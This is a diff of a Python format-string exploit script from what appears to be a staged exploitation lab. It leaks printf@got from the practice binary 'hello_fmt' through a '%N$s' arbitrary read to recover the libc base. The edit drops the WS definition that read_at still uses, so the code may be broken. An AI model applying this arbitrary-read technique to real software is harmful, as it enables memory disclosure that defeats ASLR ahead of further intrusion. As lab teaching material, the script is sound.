@@ -1,9 +1,4 @@
-"""exploit_fmt_read.py の段階。"""
-from .common import *  # noqa: F401,F403
-
-from . import marker as stage_marker
-# -*- coding: utf-8 -*-
-"""`%s` で任意の場所を読む（x64 / qemu 越し）。aarch64 の Lv19 と対。
+"""`%s` で任意の場所を読む（x64 / qemu 越し）。aarch64 の Lv19 と対（exploit_fmt_read.py の段階）。
 
 題材は `hello_fmt`（部分 RELRO ではない Full RELRO 版）。GOT は**書けないが読める**ので、
 `printf@got` の中身を `%s` で吸い出せば libc のベースが分かる。書式文字列バグが
@@ -21,6 +16,9 @@ printf 側は書式文字列の直後で止まり、余計な `A` やポイン�
 自己検証: libc のベースを読んだら、その先頭 4 バイトが `\\x7fELF` であることを確かめる。
 「それらしい値が出た」で終わらせない。
 """
+from .common import *
+
+from . import marker as stage_marker
 
 
 
@@ -29,7 +27,7 @@ BIN = "hello_fmt"
 MAIN_IDX = 45            # PIE + main
 BUF_IDX = 6              # buf+0
 PTR_OFF = 96             # ポインタを置くオフセット（18 番目の引数）
-WS = set(b"\t\n\x0b\x0c\r ")
+PTR_IDX = BUF_IDX + PTR_OFF // 8
 
 
 def read_at(io, addr, timeout=3):
@@ -37,11 +35,16 @@ def read_at(io, addr, timeout=3):
     dst = addr.to_bytes(8, "little")
     if any(b in WS for b in dst):
         return None
-    fmt = b"%18$s|"
+    fmt = f"%{PTR_IDX}$s|".encode()
     payload = fmt + b"\x00" * (PTR_OFF - len(fmt)) + dst
     io.sendline(payload)
-    out = io.recvuntil(b"|", timeout=timeout)[:-1]
-    io.recvline(timeout=1)                    # putchar('\n') を捨てる
+    raw = io.recvuntil(b"|", timeout=timeout)
+    if not raw.endswith(b"|"):
+        log.debug(f"read_at({addr:#x}): 区切り '|' 未着（タイムアウト／切断: {raw!r}）")
+        return None
+    out = raw[:-1]
+    if not io.recvline(timeout=1):            # putchar('\n') を捨てる
+        log.debug(f"read_at({addr:#x}): 改行待機がタイムアウト")
     return out if out else None
 
 
